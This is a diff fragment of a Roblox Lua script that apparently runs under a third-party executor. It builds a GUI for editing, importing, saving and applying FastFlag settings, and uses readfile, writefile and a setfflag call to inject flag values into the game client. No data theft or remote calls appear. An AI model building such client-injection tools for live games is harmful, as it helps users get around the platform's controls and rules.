+ImpBox.TextColor3 = C.TxtDark
+ImpBox.PlaceholderColor3 = C.TxtGray
+ImpBox.TextXAlignment = Enum.TextXAlignment.Left
+ImpBox.TextYAlignment = Enum.TextYAlignment.Top
+ImpBox.ClearTextOnFocus = false
+Instance.new("UICorner", ImpBox).CornerRadius = UDim.new(0, 6)
+local ImpBoxStk = Instance.new("UIStroke", ImpBox)
+ImpBoxStk.Color = C.Border
+
+local ImpCancel = MakeActionBtn("Cancel", 80)
+ImpCancel.Parent = ImportPanel
+ImpCancel.Position = UDim2.new(1, -280, 1, -38)
+local ImpAppend = MakeActionBtn("Add to Existing", 95, C.Blue)
+ImpAppend.Parent = ImportPanel
+ImpAppend.Position = UDim2.new(1, -192, 1, -38)
+local ImpReplace = MakeActionBtn("Replace All", 85, C.Red)
+ImpReplace.Parent = ImportPanel
+ImpReplace.Position = UDim2.new(1, -90, 1, -38)
+
+-- Flag Editor Modal
+local EditPanel = MakePanel(470, 360)
+local EdTitle = Instance.new("TextLabel", EditPanel)
+EdTitle.Size = UDim2.new(1, -24, 0, 24)
+EdTitle.Position = UDim2.new(0, 16, 0, 12)
+EdTitle.BackgroundTransparency = 1
+EdTitle.Text = "FastFlag Configuration Editor"
+EdTitle.Font = Enum.Font.GothamBold
+EdTitle.TextSize = 13
+EdTitle.TextColor3 = C.TxtDark
+EdTitle.TextXAlignment = Enum.TextXAlignment.Left
+
+local SearchBox = Instance.new("TextBox", EditPanel)
+SearchBox.Size = UDim2.new(1, -32, 0, 28)
+SearchBox.Position = UDim2.new(0, 16, 0, 42)
+SearchBox.BackgroundColor3 = C.CBoxBg
+SearchBox.PlaceholderText = "Search flags..."
+SearchBox.Font = Enum.Font.GothamMedium
+SearchBox.TextSize = 11
+SearchBox.TextColor3 = C.TxtDark
+SearchBox.PlaceholderColor3 = C.TxtGray
+Instance.new("UICorner", SearchBox).CornerRadius = UDim.new(0, 6)
+local SrchStk = Instance.new("UIStroke", SearchBox)
+SrchStk.Color = C.Border
+
+local EditScroll = Instance.new("ScrollingFrame", EditPanel)
+EditScroll.Size = UDim2.new(1, -32, 1, -135)
+EditScroll.Position = UDim2.new(0, 16, 0, 78)
+EditScroll.BackgroundColor3 = C.EditorBg
+EditScroll.ScrollBarThickness = 4
+EditScroll.ScrollBarImageColor3 = C.Border
+EditScroll.CanvasSize = UDim2.new(0, 0, 0, 0)
+Instance.new("UICorner", EditScroll).CornerRadius = UDim.new(0, 6)
+local EditStk = Instance.new("UIStroke", EditScroll)
+EditStk.Color = C.Border
+local EL = Instance.new("UIListLayout", EditScroll)
+EL.SortOrder = Enum.SortOrder.LayoutOrder
+EL.Padding = UDim.new(0, 4)
+
+local function LoadEditPanel(srch)
+    for _, x in ipairs(EditScroll:GetChildren()) do
+        if x:IsA("Frame") then x:Destroy() end
+    end
+    local cnt = ""
+    pcall(function() cnt = readfile(F_PATH) end)
+    if cnt and cnt ~= "" then
+        local dec = AutoRepairJSON(cnt)
+        if type(dec) == "table" then
+            for k, v in pairs(dec) do
+                if type(k) == "string" and (not srch or srch == "" or k:lower():find(srch:lower())) then
+                    local R = Instance.new("Frame", EditScroll)
+                    R.Size = UDim2.new(1, -8, 0, 32)
+                    R.BackgroundColor3 = C.CBoxBg
+                    Instance.new("UICorner", R).CornerRadius = UDim.new(0, 6)
+
+                    local Nm = Instance.new("TextLabel", R)
+                    Nm.Size = UDim2.new(0, 150, 1, 0)
+                    Nm.Position = UDim2.new(0, 10, 0, 0)
+                    Nm.BackgroundTransparency = 1
+                    Nm.Text = k
+                    Nm.Font = Enum.Font.Code
+                    Nm.TextSize = 11
+                    Nm.TextColor3 = C.TxtDark
+                    Nm.TextXAlignment = Enum.TextXAlignment.Left
+
+                    local ValBox = Instance.new("TextBox", R)
+                    ValBox.Size = UDim2.new(0, 90, 1, -8)
+                    ValBox.Position = UDim2.new(0, 165, 0.5, -12)
+                    ValBox.BackgroundColor3 = C.EditorBg
+                    ValBox.Text = tostring(v)
+                    ValBox.Font = Enum.Font.Code
+                    ValBox.TextSize = 11
+                    ValBox.TextColor3 = C.TxtDark
+                    Instance.new("UICorner", ValBox).CornerRadius = UDim.new(0, 4)
+                    local VStk = Instance.new("UIStroke", ValBox)
+                    VStk.Color = C.Border
+
+                    local Sv = Instance.new("TextButton", R)
+                    Sv.Size = UDim2.new(0, 44, 1, -8)
+                    Sv.Position = UDim2.new(1, -98, 0.5, -12)
+                    Sv.BackgroundColor3 = C.Blue
+                    Sv.Text = "Set"
+                    Sv.Font = Enum.Font.GothamBold
+                    Sv.TextSize = 11
+                    Sv.TextColor3 = C.TxtWhite
+                    Instance.new("UICorner", Sv).CornerRadius = UDim.new(0, 4)
+
+                    local Del = Instance.new("TextButton", R)
+                    Del.Size = UDim2.new(0, 44, 1, -8)
+                    Del.Position = UDim2.new(1, -48, 0.5, -12)
+                    Del.BackgroundColor3 = C.DarkRed
+                    Del.Text = "Del"
+                    Del.Font = Enum.Font.GothamBold
+                    Del.TextSize = 11
+                    Del.TextColor3 = C.TxtWhite
+                    Instance.new("UICorner", Del).CornerRadius = UDim.new(0, 4)
+
+                    Sv.MouseButton1Click:Connect(function()
+                        local nv = ValBox.Text
+                        if tonumber(nv) then nv = tonumber(nv)
+                        elseif nv:lower() == "true" then nv = true
+                        elseif nv:lower() == "false" then nv = false end
+                        local curCnt = ""
+                        pcall(function() curCnt = readfile(F_PATH) end)
+                        local curDec = AutoRepairJSON(curCnt)
+                        if type(curDec) == "table" then
+                            curDec[k] = nv
+                            pcall(function() writefile(F_PATH, HttpService:JSONEncode(curDec)) end)
+                            RefreshLists()
+                        end
+                    end)
+
+                    Del.MouseButton1Click:Connect(function()
+                        local curCnt = ""
+                        pcall(function() curCnt = readfile(F_PATH) end)
+                        local curDec = AutoRepairJSON(curCnt)
+                        if type(curDec) == "table" then
+                            curDec[k] = nil
+                            pcall(function() writefile(F_PATH, HttpService:JSONEncode(curDec)) end)
+                            RefreshLists()
+                            R:Destroy()
+                        end
+                    end)
+                end
+            end
+        end
+    end
+    EditScroll.CanvasSize = UDim2.new(0, 0, 0, EL.AbsoluteContentSize.Y + 10)
+end
+
+SearchBox:GetPropertyChangedSignal("Text"):Connect(function()
+    LoadEditPanel(SearchBox.Text)
+end)
+EL:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
+    EditScroll.CanvasSize = UDim2.new(0, 0, 0, EL.AbsoluteContentSize.Y + 10)
+end)
+
+local AddRow = Instance.new("Frame", EditPanel)
+AddRow.Size = UDim2.new(1, -32, 0, 34)
+AddRow.Position = UDim2.new(0, 16, 1, -44)
+AddRow.BackgroundTransparency = 1
+
+local NewName = Instance.new("TextBox", AddRow)
+NewName.Size = UDim2.new(0, 185, 1, -4)
+NewName.Position = UDim2.new(0, 0, 0.5, -15)
+NewName.BackgroundColor3 = C.CBoxBg
+NewName.PlaceholderText = "Flag Key Name"
+NewName.Font = Enum.Font.GothamMedium
+NewName.TextSize = 11
+NewName.TextColor3 = C.TxtDark
+NewName.PlaceholderColor3 = C.TxtGray
+Instance.new("UICorner", NewName).CornerRadius = UDim.new(0, 4)
+local NStk = Instance.new("UIStroke", NewName)
+NStk.Color = C.Border
+
+local NewVal = Instance.new("TextBox", AddRow)
+NewVal.Size = UDim2.new(0, 95, 1, -4)
+NewVal.Position = UDim2.new(0, 195, 0.5, -15)
+NewVal.BackgroundColor3 = C.CBoxBg
+NewVal.PlaceholderText = "Value"
+NewVal.Font = Enum.Font.GothamMedium
+NewVal.TextSize = 11
+NewVal.TextColor3 = C.TxtDark
+NewVal.PlaceholderColor3 = C.TxtGray
+Instance.new("UICorner", NewVal).CornerRadius = UDim.new(0, 4)
+local NVStk = Instance.new("UIStroke", NewVal)
+NVStk.Color = C.Border
+
+local AddBtn = MakeActionBtn("Add", 55, C.Red)
+AddBtn.Parent = AddRow
+AddBtn.Position = UDim2.new(0, 298, 0.5, -15)
+local EdClose = MakeActionBtn("Close", 60)
+EdClose.Parent = AddRow
+EdClose.Position = UDim2.new(1, -60, 0.5, -15)
+
+AddBtn.MouseButton1Click:Connect(function()
+    local fn = NewName.Text
+    local fv = NewVal.Text
+    if fn ~= "" and fv ~= "" then
+        if tonumber(fv) then fv = tonumber(fv)
+        elseif fv:lower() == "true" then fv = true
+        elseif fv:lower() == "false" then fv = false end
+        local cnt = ""
+        pcall(function() cnt = readfile(F_PATH) end)
+        local dec = AutoRepairJSON(cnt)
+        if type(dec) == "table" then
+            dec[fn] = fv
+            pcall(function() writefile(F_PATH, HttpService:JSONEncode(dec)) end)
+            RefreshLists()
+            LoadEditPanel(SearchBox.Text)
+        end
+        NewName.Text = ""
+        NewVal.Text = ""
+    end
+end)
+
+ClearBtn.MouseButton1Click:Connect(function()
+    pcall(function() writefile(F_PATH, "{}") end)
+    RefreshLists()
+end)
+
+SaveConfigBtn.MouseButton1Click:Connect(function()
+    ImportPanel.Visible = false
+    EditPanel.Visible = false
+    ConfigNameBox.Text = ""
+    OpenPanel(SaveConfigPanel)
+end)
+
+CfgCancelBtn.MouseButton1Click:Connect(function() ClosePanel(SaveConfigPanel) end)
+CfgSaveBtn.MouseButton1Click:Connect(function()
+    local name = ConfigNameBox.Text:gsub('^%s*(.-)%s*$', '%1')
+    if name ~= "" then
+        local cnt = ""
+        pcall(function() cnt = readfile(F_PATH) end)
+        local activeDec = AutoRepairJSON(cnt)
+        
+        local cfgCnt = ""
+        pcall(function() cfgCnt = readfile(CONFIGS_PATH) end)
+        local ok, savedConfigs = pcall(function() return HttpService:JSONDecode(cfgCnt) end)
+        if not ok or type(savedConfigs) ~= "table" then
+            savedConfigs = {}
+        end
+
+        savedConfigs[name] = activeDec
+        pcall(function() writefile(CONFIGS_PATH, HttpService:JSONEncode(savedConfigs)) end)
+        
+        CfgSaveBtn.Text = "Saved!"
+        RefreshLists()
+        task.delay(1.2, function()
+            CfgSaveBtn.Text = "Save Config"
+            ClosePanel(SaveConfigPanel)
+        end)
+    end
+end)
+
+ImportBtn.MouseButton1Click:Connect(function()
+    EditPanel.Visible = false
+    SaveConfigPanel.Visible = false
+    OpenPanel(ImportPanel)
+    ImpBox.Text = ""
+end)
+
+EditBtn.MouseButton1Click:Connect(function()
+    ImportPanel.Visible = false
+    SaveConfigPanel.Visible = false
+    OpenPanel(EditPanel)
+    LoadEditPanel(SearchBox.Text)
+end)
+
+ImpCancel.MouseButton1Click:Connect(function() ClosePanel(ImportPanel) end)
+EdClose.MouseButton1Click:Connect(function() ClosePanel(EditPanel) end)
+
+ImpAppend.MouseButton1Click:Connect(function()
+    if ImpBox.Text ~= "" then
+        local newFlags = AutoRepairJSON(ImpBox.Text)
+        local currentFlags = AutoRepairJSON(readfile(F_PATH))
+        if type(newFlags) == "table" and type(currentFlags) == "table" then
+            for k, v in pairs(newFlags) do
+                currentFlags[k] = v
+            end
+            pcall(function() writefile(F_PATH, HttpService:JSONEncode(currentFlags)) end)
+            RefreshLists()
+        end
+    end
+    ClosePanel(ImportPanel)
+end)
+
+ImpReplace.MouseButton1Click:Connect(function()
+    if ImpBox.Text ~= "" then
+        local _, repairedJson = AutoRepairJSON(ImpBox.Text)
+        pcall(function() writefile(F_PATH, repairedJson) end)
+        RefreshLists()
+    end
+    ClosePanel(ImportPanel)
+end)
+
+InjectBtn.MouseButton1Click:Connect(function()
+    local cnt = ""
+    pcall(function() cnt = readfile(F_PATH) end)
+    if cnt and cnt ~= "" then
+        local decoded, validJson = AutoRepairJSON(cnt)
+        if type(decoded) == "table" then
+            if writefile then
+                pcall(function() writefile(F_PATH, validJson) end)
+            end
+            for flagName, val in pairs(decoded) do
+                if setfflagFunc then
+                    pcall(function() setfflagFunc(flagName, tostring(val)) end)
+                    pcall(function() setfflagFunc(CleanFlagName(flagName), tostring(val)) end)
+                end
+            end
+            InjectBtn.Text = "Applied!"
+            RefreshLists()
+        else
+            InjectBtn.Text = "Error"
+        end
+    else
+        InjectBtn.Text = "Error"
+    end
+    task.delay(2, function() InjectBtn.Text = "Apply Flags" end)
+end)
+
+local function Kill()
+    local tw = Tween(UiScale, {Scale = 0.01}, 0.25, Enum.EasingStyle.Quart, Enum.EasingDirection.In)
+    tw.Completed:Connect(function()
+        pcall(function() ScreenGui:Destroy() end)
+    end)
+end
+
+WipeBtn.MouseButton1Click:Connect(Kill)
+ClsBtn.MouseButton1Click:Connect(Kill)
+MinBtn.MouseButton1Click:Connect(function()
+    Main.Visible = not Main.Visible
+    if not Main.Visible then
+        ImportPanel.Visible = false
+        EditPanel.Visible = false
+        SaveConfigPanel.Visible = false
+    end
+end)
+
+-- Dragging
+local drag, dInput, dStart, sPos = false, nil, nil, nil
+TopBar.InputBegan:Connect(function(inp)
+    if inp.UserInputType == Enum.UserInputType.MouseButton1 or inp.UserInputType == Enum.UserInputType.Touch then
+        drag = true
+        dStart = inp.Position
+        sPos = Main.Position
+        inp.Changed:Connect(function()
+            if inp.UserInputState == Enum.UserInputState.End then drag = false end
+        end)
+    end
+end)
+TopBar.InputChanged:Connect(function(inp)
+    if inp.UserInputType == Enum.UserInputType.MouseMovement or inp.UserInputType == Enum.UserInputType.Touch then
+        dInput = inp
+    end
+end)
+UserInputService.InputChanged:Connect(function(inp)
+    if inp == dInput and drag then
+        local delta = inp.Position - dStart
+        Main.Position = UDim2.new(sPos.X.Scale, sPos.X.Offset + (delta.X / UiScale.Scale), sPos.Y.Scale, sPos.Y.Offset + (delta.Y / UiScale.Scale))
+    end
+end)
+
+-- Cleanup Handler
+_G.ShystxLazyEngineCleanup = function()
+    cleanupCharacter()
+    for _, conn in ipairs(engineConnections) do
+        if conn then conn:Disconnect() end
+    end
+    engineConnections = {}
+    pcall(function() ScreenGui:Destroy() end)
+end
